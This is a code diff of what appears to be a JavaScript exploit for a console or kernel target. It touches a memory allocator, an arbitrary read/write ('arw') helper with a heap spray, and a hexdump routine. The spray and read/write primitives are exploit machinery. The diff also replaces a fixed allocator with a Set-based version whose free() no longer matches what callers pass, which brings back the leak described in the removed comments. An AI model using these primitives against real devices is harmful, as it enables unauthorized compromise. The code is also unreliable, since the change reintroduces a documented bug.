@@ -7,34 +7,21 @@ let libc_base = undefined;
 let libkernel_base = undefined;
 
 const mem = {
-  // Track allocations by the pointer returned to callers. Previously this Set
-  // stored ArrayBuffers, while free() was almost always passed ab.data(); as a
-  // result, delete() did not find the allocation and native buffers accumulated.
-  allocs: new Map(),
+  allocs: new Set(),
   alloc(len, pair = false) {
     const ab = new ArrayBuffer(len);
-    const addr = ab.data();
-    this.allocs.set(addr, ab);
-    return pair ? [ab, addr] : addr;
+    this.allocs.add(ab);
+    return pair ? [ab, ab.data()] : ab.data();
   },
-  free(addr) {
-    const ab = this.allocs.get(addr);
-    if (!ab) return false;
-
-    // Remove from the registry before freeing so a repeated free is harmless.
-    this.allocs.delete(addr);
-    if (typeof ab.free === 'function') {
-      ab.free();
-    }
-    return true;
+  free(ab) {
+    return this.allocs.delete(ab);
   },
   free_all() {
-    for (const [addr, ab] of this.allocs) {
-      this.allocs.delete(addr);
-      if (typeof ab.free === 'function') {
-        ab.free();
-      }
+    for (const ab of this.allocs) {
+      ab.free(); // fix to avoid crash
     }
+
+    this.allocs.clear();
   },
   copy(dst, src, len) {
     const src_u8 = new Uint8Array(ArrayBuffer.from(src, len));
@@ -123,7 +110,7 @@ const arw = {
         const spray = new Array(crafted.length - 3);
 
         let i = 0;
-        spray[i++] = 1n;
+        spray[i++] = BigInt(1);
         spray[i++] = new ArrayBuffer(0x400000);
         spray[i++] = new ArrayBuffer(0x400000);
         for (; i < spray.length; i++) {
@@ -1011,6 +998,7 @@ function hexdump(addr, len) {
   if (len % 8 !== 0) {
     throw new Error('len not multiple of 8 !!');
   }
+
   logger.debug(`${addr} hexdump:`);
 
   const ab = ArrayBuffer.from(addr, len);
